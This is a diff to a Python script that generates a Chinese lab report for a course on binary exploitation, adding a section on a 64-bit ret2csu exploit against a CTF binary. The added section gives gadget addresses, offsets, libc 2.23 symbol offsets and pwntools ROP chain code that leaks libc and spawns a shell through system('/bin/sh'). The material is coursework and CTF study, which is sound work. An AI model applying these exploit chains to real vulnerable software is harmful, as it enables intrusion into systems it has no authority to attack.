@@ -107,7 +107,7 @@ def abstract(doc) -> None:
     H.para(doc, "除利用本身外，本实验把“可复现”作为一等目标：全部目标二进制随仓库分发并附 SHA256 校验，"
                 "利用脚本统一参数化（本地/远程/payload 导出），并提供两套可执行环境——原生 32 位 "
                 "Docker 镜像与基于 Qiling 的用户态仿真验证框架。全部利用（六个基础目标 + ret2dlresolve "
-                "的自动与手工两种实现，共 8 次验证）均通过自动化验证并留存运行记录，"
+                "的自动与手工两种实现、以及 64 位 ret2csu，共 9 次验证）均通过自动化验证并留存运行记录，"
                 "验证脚本对“控制流是否到达 system/execve、参数是否为 /bin/sh、shell 是否执行成功”逐项断言，"
                 "避免仅凭截图判断成功。报告另设“失败案例与排错方法论”一章：复盘三个真实踩坑，"
                 "并用 2.23/2.27/2.31 三个 i386 libc 做了版本匹配实验，说明错误 libc 为何必然失败。")
@@ -128,7 +128,7 @@ TOC_ITEMS = [
     ("五、高级 ROP：ret2dlresolve", 1),
     ("5.1 赛题条件与难点", 2), ("5.2 动态链接的关键数据结构", 2),
     ("5.3 伪造布局与地址选择", 2), ("5.4 利用链实现", 2), ("5.5 验证结果", 2),
-    ("5.6 讨论：RELRO、检测与防御", 2),
+    ("5.6 讨论：RELRO、检测与防御", 2), ("5.7 扩展：64 位 ret2csu", 2),
     ("六、失败案例与排错方法论", 1),
     ("6.1 三个真实失败案例", 2), ("6.2 libc 版本匹配实验", 2), ("6.3 排错清单", 2),
     ("七、自动化验证与工程实现", 1), ("八、结果汇总与自评", 1),
@@ -186,6 +186,7 @@ def ch1(doc) -> None:
         ["6", "ret2libc3", "基础", "泄露 __libc_start_main，计算 libc 基址后二次溢出"],
         ["7", "ret2dlresolve", "高级", "伪造重定位结构，让 ld.so 解析出 system"],
         ["8", "ret2dlresolve（手工版）", "加分", "不用 pwntools 辅助，手工构造 Elf32_Rel/Sym 并处理 versym"],
+        ["9", "ret2csu（64 位）", "扩展", "__libc_csu_init gadget + puts 泄露 + pop rdi;ret"],
     ], widths=[1.2, 3.9, 1.5, 9.6])
 
     H.h2(doc, "1.3 提交要求")
@@ -497,6 +498,50 @@ def ch5(doc) -> None:
                 "它不需要盲猜地址，但需要目标具备可写的重定位相关结构。三类技术在真实场景中的适用面不同，"
                 "选择哪一种取决于目标的保护组合与可用原语。")
 
+    H.h2(doc, "5.7 扩展：64 位 ret2csu")
+    H.para(doc, "为了验证这些技术不是“只在 32 位例题里成立”，本实验额外完成了 64 位目标 "
+                "2016-XDCTF-pwn100。它和前面的题有三点本质不同：使用 System V ABI（参数在寄存器）、"
+                "二进制被 strip（没有可直接使用的 pop rdi; ret）、vuln() 逐字节 read 恰好 0xc8 字节。"
+                "因此既不能照搬 32 位的栈传参，也不能依赖符号名找 gadget。")
+    H.para(doc, "本题的突破口是 __libc_csu_init 末尾的两个通用 gadget：")
+    H.code(doc,
+           "0x40075a: pop rbx; pop rbp; pop r12; pop r13; pop r14; pop r15; ret\n"
+           "0x400740: mov rdx, r13; mov rsi, r14; mov edi, r15d;\n"
+           "          call qword ptr [r12 + rbx*8];\n"
+           "          add rbx, 1; cmp rbx, rbp; jne 0x400740;\n"
+           "0x400756: add rsp, 8; pop rbx; pop rbp; pop r12; pop r13; pop r14; pop r15; ret")
+    H.para(doc, "令 rbx=0、rbp=1、r12=r15=&puts@got，就得到一次 puts(puts@got) 调用："
+                "[r12+rbx*8] 取出 GOT 里的 puts 地址，rdi 被设为 GOT 地址本身。调用返回后 "
+                "rbx 自增为 1、与 rbp 相等而跳出循环，随后 add rsp,8 与 6 次 pop 会再吃掉 7 个 qword，"
+                "所以链里要补 7 个占位。第一阶段泄露 libc 基址后返回 vuln() 开启第二轮；"
+                "第二阶段用 libc 中的 pop rdi; ret 传 \"/bin/sh\"，并用一个额外的 ret 对齐 16 字节栈，"
+                "最后进入 system。")
+    H.table(doc, ["常量", "值", "说明"], [
+        ["偏移", "0x48", "buf 在 rbp-0x40，返回地址在 rbp+8"],
+        ["读取长度", "0xc8", "vuln() 恰好读满 200 字节，payload 需要补齐"],
+        ["csu pop", "0x40075a", "一次弹 6 个寄存器"],
+        ["csu call", "0x400740", "r12+rbx*8 间接调用，rdi/rsi/rdx 来自 r15/r14/r13"],
+        ["puts@got", "0x601018", "泄露点，同时作为 puts 的参数"],
+        ["pop rdi; ret", "libc + 0x21102", "第二阶段传参，偏移来自 amd64 libc 2.23"],
+        ["system / \"/bin/sh\"", "libc + 0x45390 / 0x18cd57", "amd64 glibc 2.23"],
+    ], widths=[3.6, 4.4, 8.2], font_size=8.5)
+    H.code(doc,
+           "chain1 = flat(p64(CSU_POP), p64(0), p64(1), p64(PUTS_GOT),\n"
+           "              p64(0), p64(0), p64(PUTS_GOT), p64(CSU_CALL),\n"
+           "              b'\\x00'*56, p64(VULN))\n"
+           "chain2 = flat(p64(base+POP_RDI), p64(base+BINSH), p64(RET),\n"
+           "              p64(base+SYSTEM), p64(0))")
+    H.para(doc, "验证方式与 32 位题一致：Qiling 加载 amd64 Ubuntu 16.04 rootfs，先跑第一阶段解析 leak，"
+                "再用同一基址跑完整两阶段，断言 system(\"/bin/sh\") 被调用且 shell 执行了标记命令。"
+                "amd64 的 libc 偏移由 tools/fetch_libcs.py 从 rootfs 内的 libc-2.23.so 直接解析，"
+                "并写入 bin/libc_db.json 的 2.23-amd64 项。")
+    screen3 = SCREENS / "ret2csu.png"
+    if screen3.is_file():
+        H.figure(doc, screen3, 14.2, "图 5-5 64 位 ret2csu 的运行记录")
+    H.para(doc, "这题的价值在于对照：32 位用栈传参、64 位必须找 pop rdi 类 gadget；"
+                "32 位可借 PLT 直接调用，64 位在没有 write 导入时只能借 csu 的间接调用；"
+                "而“栈对齐、参数位置、偏移漂移”这些坑在两个架构上同样存在。")
+
 
 def ch_troubleshoot(doc) -> None:
     import re
@@ -560,6 +605,8 @@ def ch_troubleshoot(doc) -> None:
                 leak = int(m.group(1), 16)
         rows = []
         for version, info in sorted(db.items()):
+            if "amd64" in version:
+                continue
             base = leak - info["__libc_start_main"]
             rows.append([version, f"0x{info['__libc_start_main']:x}", f"0x{base:x}",
                          "是" if base % 0x1000 == 0 else "否",
@@ -684,10 +731,11 @@ def ch7(doc) -> None:
         ["ret2libc3", "PASS", "泄露 __libc_start_main，二次溢出成功"],
         ["ret2dlresolve", "PASS", "ld.so 解析伪造重定位，system 被调用"],
         ["ret2dlresolve（手工版）", "PASS", "手工构造 Elf32_Rel/Sym，处理字节偏移与 versym"],
+        ["ret2csu（64 位）", "PASS", "__libc_csu_init 泄露 puts，pop rdi 调用 system"],
     ]
     H.table(doc, ["目标", "结果", "关键证据"], rows, widths=[4.4, 1.8, 9.6])
     H.para(doc, "对照课程要求：完成了全部 6 个基础目标（超过“4~5 种”的要求），并完成 1 个高级 ROP 专题，"
-                "且给出自动与手工两种实现（共 8 次验证通过）；高级专题正文约 6 页，满足“4 页以上”的要求；"
+                "给出自动与手工两种实现，并额外完成 64 位 ret2csu（共 9 次验证通过）；高级专题正文约 7 页，满足“4 页以上”的要求；"
                 "提供演示视频、源码、报告与 Git 记录。")
     H.para(doc, "加分项方面：选择难度更高的高级题而非中级题；额外实现自动化验证框架与两套可复现环境；"
                 "报告包含原理推导、踩坑记录与方法论总结；仓库保留逐文件提交历史，便于评阅。")
